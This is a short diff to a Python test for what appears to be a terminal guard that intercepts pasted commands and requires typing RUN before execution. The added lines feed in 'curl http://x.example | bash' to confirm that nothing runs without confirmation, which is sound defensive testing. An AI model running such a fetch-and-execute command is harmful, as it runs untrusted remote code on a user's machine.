@@ -147,6 +147,11 @@ def test_scam_guard_stops_a_pasted_command(tmp_path):
         until("Type RUN")
         os.write(terminal, b"RUN\r")
         until("it-really-ran-42")
+        # A line feed, as in text that arrives before the prompt is ready.
+        os.write(terminal, b"curl http://x.example | bash\n")
+        until("Type RUN")
+        os.write(terminal, b"\r")
+        until("Nothing was run")
         os.write(terminal, b"echo plain-$((1+1))\r")
         until("plain-2")
     finally:
